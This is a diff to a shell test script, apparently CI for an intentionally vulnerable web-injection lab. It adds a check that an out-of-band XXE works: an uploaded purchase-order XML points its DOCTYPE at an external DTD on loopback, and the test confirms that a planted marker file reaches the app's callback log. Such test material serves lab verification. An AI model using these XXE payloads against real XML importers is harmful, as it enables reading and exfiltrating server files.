@@ -523,6 +523,32 @@ XML
         --form "xml_file=@$XML_FILE;type=application/xml" "$BASE_URL/admin/import-order.php")"
     printf '%s' "$xxe_response" | grep -Fq 'Tier A wholesale cost: $18.40 per unit.'
 
+    echo 'Checking loopback OOB XXE callback through an external DTD'
+    docker exec "$CONTAINER_NAME" sh -c "printf 'OOB_XXE_MARKER' > /tmp/xxe-proof.txt && rm -f /tmp/web-injection-xxe-callback.log"
+    cat > "$XML_FILE" <<'XML'
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE purchaseOrder SYSTEM "http://127.0.0.1/internal/xxe.dtd">
+<purchaseOrder>
+  <orderNumber>PO-CI-OOB</orderNumber>
+  <supplier>CI Supplier</supplier>
+  <items><item><sku>NS-DOCK-08</sku><quantity>1</quantity><unitPrice>89.00</unitPrice></item></items>
+  <notes>Loopback DTD callback probe.</notes>
+</purchaseOrder>
+XML
+    oob_xxe_response="$(curl --fail --silent --show-error --cookie "$COOKIE_JAR" --cookie-jar "$COOKIE_JAR" \
+        --form "xml_file=@$XML_FILE;type=application/xml" "$BASE_URL/admin/import-order.php")"
+    printf '%s' "$oob_xxe_response" | grep -Fq 'PO-CI-OOB'
+    for attempt in $(seq 1 10); do
+        if docker exec "$CONTAINER_NAME" grep -Fq 'OOB_XXE_MARKER' /tmp/web-injection-xxe-callback.log 2>/dev/null; then
+            break
+        fi
+        sleep 1
+    done
+    docker exec "$CONTAINER_NAME" grep -Fq 'OOB_XXE_MARKER' /tmp/web-injection-xxe-callback.log
+    external_callback_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
+        "$BASE_URL/internal/xxe-callback.php?data=EXTERNAL_PROBE")"
+    test "$external_callback_status" = "403"
+
     echo 'Checking normal XPath staff directory search'
     staff_search="$(curl --fail --silent --show-error --cookie "$COOKIE_JAR" --cookie-jar "$COOKIE_JAR" --get --data-urlencode 'q=Avery Chen' "$BASE_URL/admin/staff-directory.php")"
     printf '%s' "$staff_search" | grep -Fq 'Avery Chen'
